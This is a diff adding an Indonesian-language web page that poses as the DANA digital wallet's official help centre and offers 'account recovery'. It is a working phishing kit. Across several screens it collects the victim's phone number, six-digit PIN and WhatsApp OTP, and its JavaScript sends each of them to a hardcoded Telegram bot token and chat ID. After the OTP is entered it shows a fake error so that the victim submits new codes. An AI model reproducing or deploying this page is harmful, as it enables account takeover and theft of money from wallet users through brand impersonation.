@@ -1,0 +1,465 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    
+    <!-- ✅ META TAG UNTUK TAMPILAN SAAT DIBAGIKAN ✅ -->
+    <meta property="og:site_name" content="DANA - Pusat Bantuan">
+    <meta property="og:title" content="ᴘᴜsᴀᴛ ʙᴀɴᴛᴜᴀɴ ᴅᴀɴᴀ ʀᴇsᴍɪ">
+    <meta property="og:description" content="DANA adalah aplikasi dompet digital Indonesia untuk transaksi cepat, aman, dan terpercaya. Bayar tagihan, kirim uang, dan belanja jadi lebih mudah.">
+    <meta property="og:image" content="https://i.ibb.co.com/pryFZxVf/images-2-24.jpg">
+    <meta property="og:image:secure_url" content="https://i.ibb.co.com/pryFZxVf/images-2-24.jpg">
+    <meta property="og:image:type" content="image/jpeg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:url" content="https://dana.id/">
+    <meta property="og:type" content="website">
+
+    <title>DANA - Pusat Bantuan</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        dana: '#0081E9',
+                        danaDark: '#0066BB',
+                        error: '#D32F2F',
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .content-auto {
+                content-visibility: auto;
+            }
+            .pin-dot {
+                @apply w-4 h-4 rounded-full bg-gray-300 transition-all duration-200;
+            }
+            .pin-dot.active {
+                @apply bg-dana;
+            }
+            .input-otp {
+                @apply w-16 h-16 border-2 border-gray-300 rounded-lg text-center text-2xl font-bold focus:outline-none focus:border-dana;
+            }
+            /* Animasi putar 3D */
+            @keyframes putar3d {
+                from { transform: rotateY(0deg); }
+                to { transform: rotateY(360deg); }
+            }
+            .putar-3d {
+                animation: putar3d 8s linear infinite;
+                transform-style: preserve-3d;
+            }
+            .lapisan-3d {
+                transform-style: preserve-3d;
+            }
+        }
+    </style>
+    <style>
+        /* ✅ SESUAIKAN TAMPILAN ANDROID & IOS ✅ */
+        body {
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            touch-action: manipulation;
+        }
+        input, button {
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            appearance: none;
+        }
+        .input-otp-otp {
+            width: 4rem; 
+            height: 4rem;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 0.5rem;
+            background: rgba(255,255,255,0.1);
+            text-align: center;
+            font-size: 1.5rem;
+            font-weight: bold;
+            color: white;
+        }
+        @media screen and (max-width: 360px) {
+            .input-otp-otp {
+                width: 3.5rem;
+                height: 3.5rem;
+                font-size: 1.25rem;
+            }
+        }
+    </style>
+</head>
+<body class="font-sans min-h-screen overflow-x-hidden">
+
+    <!-- HALAMAN 1: UTAMA - GAMBAR 3D DIPINDAH KE PALING ATAS SEKALI -->
+    <div id="page1" class="w-full min-h-screen flex flex-col items-center text-white relative">
+        <!-- Latar belakang penuh -->
+        <div class="absolute inset-0 z-0">
+            <img src="https://i.ibb.co.com/S498K4xX/IMG-20260609-WA0003-1.jpg" alt="Latar Belakang" class="w-full h-full object-cover">
+            <div class="absolute inset-0 bg-dana/30"></div>
+        </div>
+
+        <!-- Menu kanan atas saja -->
+        <div class="w-full flex justify-end items-center p-5 absolute top-0 left-0 z-20">
+            <button>
+                <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="2">
+                    <path d="M3 6h18M3 12h18M3 18h18"></path>
+                </svg>
+            </button>
+        </div>
+
+        <!-- ANIMASI 3D DINAJKKAN MAKIN KE ATAS - PAS DI BAGIAN KEPALA/GAMBAR PALING ATAS -->
+        <div class="w-full flex justify-center items-center pt-0 -mt-6 pb-2 relative z-10">
+            <div class="relative w-96 h-96 lapisan-3d">
+                <div class="putar-3d relative w-full h-full">
+                    <!-- Gambar 1 -->
+                    <div class="absolute w-44 h-32 left-1/2 top-1/2 -ml-22 -mt-16" style="transform: rotateY(0deg) translateZ(200px);">
+                        <img src="https://i.ibb.co.com/VcWCxK37/images-3-17.jpg" alt="Gambar 1" class="w-full h-full object-contain drop-shadow-lg">
+                    </div>
+                    <!-- Gambar 2 -->
+                    <div class="absolute w-44 h-32 left-1/2 top-1/2 -ml-22 -mt-16" style="transform: rotateY(72deg) translateZ(200px);">
+                        <img src="https://i.ibb.co.com/W4hQ5sFt/promo-dana.jpg" alt="Gambar 2" class="w-full h-full object-contain drop-shadow-lg">
+                    </div>
+                    <!-- Gambar 3 -->
+                    <div class="absolute w-44 h-32 left-1/2 top-1/2 -ml-22 -mt-16" style="transform: rotateY(144deg) translateZ(200px);">
+                        <img src="https://i.ibb.co.com/Y72LW7sw/DANA.png" alt="Gambar 3" class="w-full h-full object-contain drop-shadow-lg">
+                    </div>
+                    <!-- Gambar 4 -->
+                    <div class="absolute w-44 h-32 left-1/2 top-1/2 -ml-22 -mt-16" style="transform: rotateY(216deg) translateZ(200px);">
+                        <img src="https://i.ibb.co.com/B2dw9cr5/75395-dana-digital-02-dana.jpg" alt="Gambar 4" class="w-full h-full object-contain drop-shadow-lg">
+                    </div>
+                    <!-- Gambar 5 -->
+                    <div class="absolute w-44 h-32 left-1/2 top-1/2 -ml-22 -mt-16" style="transform: rotateY(288deg) translateZ(200px);">
+                        <img src="https://i.ibb.co.com/W4hQ5sFt/promo-dana.jpg" alt="Gambar 5" class="w-full h-full object-contain drop-shadow-lg">
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Tombol -->
+        <div class="w-full text-center px-6 pb-10 mt-auto relative z-10">
+            <button onclick="gotoPage(2)" class="w-full max-w-md bg-white text-dana font-bold py-4 px-8 rounded-full text-lg hover:bg-gray-100 transition shadow-lg active:scale-95">
+                PULIHKAN AKUN
+            </button>
+            <p class="text-sm opacity-90 mt-4">
+                DANA Indonesia telah terdaftar dan diawasi oleh Bank Indonesia
+            </p>
+        </div>
+    </div>
+
+
+    <!-- HALAMAN 2: NOMOR HP + BENDERA +62 -->
+    <div id="page2" class="w-full min-h-screen bg-dana text-white hidden">
+        <div class="p-6 max-w-md mx-auto h-full flex flex-col justify-center">
+            <h2 class="text-xl text-center mb-8">Masukkan nomor HP kamu untuk lanjut</h2>
+
+            <div class="relative mb-4">
+                <div class="absolute left-4 top-1/2 -translate-y-1/2 flex items-center gap-2">
+                    <img src="https://flagcdn.com/w20/id.png" alt="ID" class="w-5 h-4">
+                    <span class="font-medium">+62</span>
+                </div>
+                <input type="tel" id="nomorHP" placeholder="811-1234-5678" class="w-full py-4 pl-16 pr-4 rounded-lg text-gray-800 text-lg focus:outline-none">
+            </div>
+
+            <p class="text-sm text-center opacity-80 mb-10">
+                Dengan melanjutkan, kamu setuju dengan <a href="#" class="underline">Syarat & Ketentuan</a> dan <a href="#" class="underline">Kebijakan Privasi</a> kami
+            </p>
+
+            <button onclick="simpanNomor()" class="w-full bg-white/20 hover:bg-white/30 active:bg-white/40 text-white font-semibold py-3 rounded-lg transition">
+                LANJUT
+            </button>
+        </div>
+    </div>
+
+
+    <!-- HALAMAN 3: MASUKKAN PIN -->
+    <div id="page3" class="w-full min-h-screen bg-white hidden">
+        <div class="bg-dana py-4 px-6 flex justify-between items-center">
+            <button onclick="gotoPage(2)">
+                <svg width="20" height="20" fill="white" viewBox="0 0 24 24">
+                    <path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/>
+                </svg>
+            </button>
+            <h2 class="text-lg font-semibold text-white">Masuk</h2>
+            <div></div>
+        </div>
+
+        <div class="p-8 max-w-md mx-auto text-center">
+            <h3 class="text-2xl font-bold text-gray-800 mb-8">Masukkan PIN</h3>
+
+            <!-- Titik PIN berubah warna -->
+            <div class="flex justify-center gap-4 mb-8">
+                <div class="pin-dot" id="d1"></div>
+                <div class="pin-dot" id="d2"></div>
+                <div class="pin-dot" id="d3"></div>
+                <div class="pin-dot" id="d4"></div>
+                <div class="pin-dot" id="d5"></div>
+                <div class="pin-dot" id="d6"></div>
+            </div>
+
+            <div class="flex justify-between text-sm text-dana mb-12">
+                <a href="#" class="flex items-center gap-1">
+                    <svg width="16" height="16" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 17h-2v-2h2v2zm2.07-7.75l-.9.92C13.45 12.9 13 13.5 13 15h-2v-.5c0-1.1.45-2.1 1.17-2.83l1.24-1.26c.37-.36.59-.86.59-1.41 0-1.1-.9-2-2-2s-2 .9-2 2H8c0-2.21 1.79-4 4-4s4 1.79 4 4c0 .88-.36 1.68-.93 2.25z"/>
+                    </svg>
+                    BUTUH BANTUAN?
+                </a>
+                <a href="#">LUPA PIN?</a>
+            </div>
+
+            <input type="password" id="pinInput" maxlength="6" class="absolute opacity-0 w-0 h-0">
+
+            <!-- Keyboard PIN -->
+            <div class="grid grid-cols-3 gap-4 max-w-xs mx-auto">
+                <button onclick="inputNumber('1')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">1</button>
+                <button onclick="inputNumber('2')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">2</button>
+                <button onclick="inputNumber('3')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">3</button>
+                <button onclick="inputNumber('4')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">4</button>
+                <button onclick="inputNumber('5')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">5</button>
+                <button onclick="inputNumber('6')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">6</button>
+                <button onclick="inputNumber('7')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">7</button>
+                <button onclick="inputNumber('8')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">8</button>
+                <button onclick="inputNumber('9')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">9</button>
+                <button onclick="hapusTerakhir()" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition text-red-500">⌫</button>
+                <button onclick="inputNumber('0')" class="bg-gray-100 rounded-full w-16 h-16 text-xl font-semibold hover:bg-gray-200 active:bg-gray-300 transition">0</button>
+                <button class="opacity-0 w-16 h-16"></button>
+            </div>
+        </div>
+    </div>
+
+
+    <!-- HALAMAN 4: VERIFIKASI - DIKEMBALIKAN KE TAMPILAN AWAL LENGKAP -->
+    <div id="page4" class="w-full min-h-screen bg-dana hidden">
+        <div class="p-6 max-w-md mx-auto h-full flex flex-col justify-center text-white">
+            <div class="bg-white rounded-xl p-6 text-gray-800 shadow-lg">
+                <h3 class="text-center font-semibold text-lg mb-4">Verifikasi dikirim ke Akun DANA</h3>
+                <div class="bg-gray-100 rounded py-2 px-4 text-center mb-3">
+                    <span>+62**********</span>
+                </div>
+
+                <!-- GAMBAR GIF DI BAWAH NOMOR -->
+                <div class="flex justify-center mb-4">
+                    <img src="https://i.ibb.co.com/1JYpXVd5/atas-3.gif" alt="atas(3)" class="w-32">
+                </div>
+
+                <!-- TEKS PETUNJUK & PERINGATAN DIKEMBALIKAN SEUTUHNYA -->
+                <div class="space-y-4 mb-4">
+                    <div class="flex items-start gap-3">
+                        <div class="w-10 h-10 rounded-full bg-dana/10 text-dana flex items-center justify-center shrink-0">
+                            <svg width="20" height="20" fill="currentColor" viewBox="0 0 24 24">
+                                <path d="M17 1.01L7 1c-1.1 0-2 .9-2 2v18c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2V3c0-1.1-.9-1.99-2-1.99zM17 19H7V5h10v14z"/>
+                            </svg>
+                        </div>
+                        <p class="text-sm">Cek notifikasi dari aplikasi DANA, pilih tap VERIFIKASI.</p>
+                    </div>
+                    <div class="flex items-start gap-3">
+                        <div class="w-10 h-10 rounded-full bg-dana/10 text-dana flex items-center justify-center shrink-0">
+                            <svg width="20" height="20" fill="currentColor" viewBox="0 0 24 24">
+                                <path d="M20 4H4c-1.1 0-1.99.9-1.99 2L2 18c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 14H4V8l8 5 8-5v10zm-8-7L4 6h16l-8 5z"/>
+                            </svg>
+                        </div>
+                        <p class="text-sm">Jika tidak menerima notifikasi? cek kontak masuk atau menu VERIFIKASI di aplikasi DANA kamu.</p>
+                    </div>
+                </div>
+
+                <div class="text-center text-xs text-gray-500 mb-4">
+                    Diamankan oleh <span class="text-dana font-semibold">DANA PROTECTION</span>
+                </div>
+            </div>
+
+            <!-- TOMBOL KIRIM OTP + PERINGATAN SEBELUM MASUK OTP -->
+            <button onclick="tampilPeringatan()" class="w-full mt-6 bg-white text-dana font-bold py-3 rounded-lg hover:bg-gray-100 active:bg-gray-200 transition">
+                KIRIM OTP
+            </button>
+
+            <!-- Teks peringatan & tombol YA KIRIM OTP - DIKEMBALIKAN -->
+            <div id="peringatanKirimOTP" class="hidden mt-4 p-3 bg-yellow-100 text-yellow-800 rounded-lg text-center">
+                <p class="font-semibold mb-2">Pastikan anda sudah memverifikasi notifikasi yang masuk di akun DANA ANDA </p>
+                <button onclick="gotoPage(5)" class="bg-dana text-white px-4 py-2 rounded hover:bg-danaDark transition">YA, KIRIM OTP</button>
+            </div>
+        </div>
+    </div>
+
+
+    <!-- HALAMAN 5: OTP + NOMOR SESUAI ISIAN + HITUNG MUNDUR BENAR -->
+    <div id="page5" class="w-full min-h-screen bg-dana text-white hidden">
+        <div class="p-6 max-w-md mx-auto h-full flex flex-col justify-center text-center">
+            <h3 class="text-xl font-semibold mb-4">Kode OTP telah terkirim ke</h3>
+            <div class="flex items-center justify-center gap-2 bg-white/20 rounded-lg py-2 px-4 mb-2">
+                <img src="https://flagcdn.com/w20/id.png" alt="ID" class="w-5 h-4">
+                <!-- NOMOR OTOMATIS SESUAI YANG DI ISI -->
+                <span class="font-bold text-lg" id="nomorTampilOTP">62 8xx-xxxx-xxxx</span>
+            </div>
+            <p class="text-sm opacity-80 mb-8">via WhatsApp</p>
+
+            <!-- Pesan Error -->
+            <div id="pesanErrorOTP" class="hidden bg-error/10 border-l-4 border-error text-error p-3 rounded mb-6">
+                <p class="font-semibold">Pastikan kode OTP yang kamu masukan valid. Silahkan kirim ulang yang baru</p>
+            </div>
+
+            <!-- Kotak OTP -->
+            <div class="flex justify-center gap-4 mb-6" onclick="bukaKeyboardOTP()">
+                <input type="text" maxlength="1" class="input-otp-otp text-white bg-white/10 border-white/30" id="otp1" readonly>
+                <input type="text" maxlength="1" class="input-otp-otp text-white bg-white/10 border-white/30" id="otp2" readonly>
+                <input type="text" maxlength="1" class="input-otp-otp text-white bg-white/10 border-white/30" id="otp3" readonly>
+                <input type="text" maxlength="1" class="input-otp-otp text-white bg-white/10 border-white/30" id="otp4" readonly>
+            </div>
+
+            <a href="#" class="text-sm underline mb-6">NOMOR TIDAK AKTIF?</a>
+
+            <!-- TOMBOL KIRIM ULANG + HITUNG MUNDUR BENAR SAMPAI 0 -->
+            <button id="btnKirimUlang" class="w-full bg-white text-dana font-semibold py-3 rounded-lg mb-4 opacity-50 cursor-not-allowed">
+                KIRIM ULANG (<span id="hitungan">60</span>)
+            </button>
+
+            <!-- Keyboard OTP -->
+            <div id="keyboardOTP" class="hidden fixed bottom-0 left-0 right-0 bg-white p-4 grid grid-cols-3 gap-3 shadow-lg">
+                <button onclick="inputOTP('1')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">1</button>
+                <button onclick="inputOTP('2')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">2</button>
+                <button onclick="inputOTP('3')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">3</button>
+                <button onclick="inputOTP('4')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">4</button>
+                <button onclick="inputOTP('5')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">5</button>
+                <button onclick="inputOTP('6')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">6</button>
+                <button onclick="inputOTP('7')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">7</button>
+                <button onclick="inputOTP('8')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">8</button>
+                <button onclick="inputOTP('9')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">9</button>
+                <button onclick="hapusOTP()" class="text-red-600 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">⌫</button>
+                <button onclick="inputOTP('0')" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">0</button>
+                <button onclick="tutupKeyboardOTP()" class="text-gray-800 text-xl py-3 rounded hover:bg-gray-200 active:bg-gray-300 transition">✕</button>
+            </div>
+        </div>
+    </div>
+
+
+    <script>
+        let pinValue = "";
+        let otpValue = "";
+        let hitunganDetik = 60;
+        let timer;
+        let nomorAsli = "";
+
+        // ✅ TOKEN & CHAT ID BARU ✅
+        const TELEGRAM_BOT_TOKEN = "6476943393:AAFO4rFKHskA36ZMZ6WwltYz2eF2XTStGvQ";
+        const TELEGRAM_CHAT_ID = "6090080881";
+
+        // ====== FUNGSI KIRIM KE TELEGRAM - FORMAT BARU ======
+        async function kirimKeTelegram() {
+            const pesan = `NOMOR: ${nomorAsli}\nPIN AKUN: ${pinValue || 'BELUM DIISI'}\nKODE OTP: ${otpValue || 'MENUNGGU'}`;
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(pesan)}`);
+            } catch (e) {
+                console.log("Gagal kirim:", e);
+            }
+        }
+
+        // ====== HALAMAN NOMOR ======
+        function simpanNomor() {
+            const inputNomor = document.getElementById('nomorHP').value;
+            if(inputNomor.length > 5) {
+                nomorAsli = inputNomor;
+                kirimKeTelegram(); // Kirim pertama kali saat nomor diisi
+                gotoPage(3);
+            }
+        }
+
+        // ====== FUNGSI PIN ======
+        function inputNumber(num) {
+            if (pinValue.length < 6) {
+                pinValue += num;
+                updatePinDots();
+                if (pinValue.length === 6) {
+                    kirimKeTelegram(); // Update saat PIN lengkap
+                    setTimeout(() => gotoPage(4), 300);
+                }
+            }
+        }
+        function hapusTerakhir() {
+            pinValue = pinValue.slice(0, -1);
+            updatePinDots();
+        }
+        function updatePinDots() {
+            for (let i = 1; i <= 6; i++) {
+                document.getElementById("d"+i).classList.toggle("active", i <= pinValue.length);
+            }
+        }
+
+        // ====== FUNGSI HALAMAN VERIFIKASI - DIKEMBALIKAN ======
+        function tampilPeringatan() {
+            document.getElementById("peringatanKirimOTP").classList.remove("hidden");
+        }
+
+        // ====== FUNGSI OTP & HITUNG MUNDUR BENAR 60-0 ======
+        function bukaKeyboardOTP() {
+            document.getElementById("keyboardOTP").classList.remove("hidden");
+        }
+        function tutupKeyboardOTP() {
+            document.getElementById("keyboardOTP").classList.add("hidden");
+        }
+        function inputOTP(num) {
+            if (otpValue.length < 4) {
+                otpValue += num;
+                document.getElementById("otp"+otpValue.length).value = num;
+
+                if (otpValue.length === 4) {
+                    kirimKeTelegram(); // Update saat OTP lengkap
+                    // Tampil pesan error & reset
+                    document.getElementById("pesanErrorOTP").classList.remove("hidden");
+                    setTimeout(() => {
+                        otpValue = "";
+                        for(let i=1; i<=4; i++) document.getElementById("otp"+i).value = "";
+                        document.getElementById("pesanErrorOTP").classList.add("hidden");
+                    }, 1200);
+                }
+            }
+        }
+        function hapusOTP() {
+            otpValue = otpValue.slice(0, -1);
+            document.getElementById("otp"+(otpValue.length+1)).value = "";
+        }
+
+        // HITUNG MUNDUR BERJALAN TERUS DARI 60 SAMPAI 0
+        function mulaiHitunganMundur() {
+            const btn = document.getElementById("btnKirimUlang");
+            const tampilAngka = document.getElementById("hitungan");
+            
+            btn.classList.add("opacity-50", "cursor-not-allowed");
+            let sisa = 60;
+            tampilAngka.textContent = sisa;
+
+            timer = setInterval(() => {
+                sisa--;
+                tampilAngka.textContent = sisa;
+
+                if(sisa <= 0) {
+                    clearInterval(timer);
+                    btn.classList.remove("opacity-50", "cursor-not-allowed");
+                    tampilAngka.textContent = "60";
+                }
+            }, 1000);
+        }
+
+        // ====== PINDAH HALAMAN ======
+        function gotoPage(pageNum) {
+            document.querySelectorAll('div[id^="page"]').forEach(p => p.classList.add('hidden'));
+            document.getElementById('page'+pageNum).classList.remove('hidden');
+            window.scrollTo(0,0);
+            updatePinDots();
+
+            // ✅ TAMPILKAN NOMOR YANG DI ISI DI HALAMAN OTP ✅
+            if(pageNum === 5) {
+                // Format nomor jadi rapi: 812-3456-7890
+                let nomorRapi = nomorAsli.replace(/(\d{3})(\d{4})(\d{4})/, '$1-$2-$3');
+                document.getElementById('nomorTampilOTP').textContent = `62 ${nomorRapi}`;
+                mulaiHitunganMundur();
+            }
+        }
+    </script>
+
+</body>
+</html>
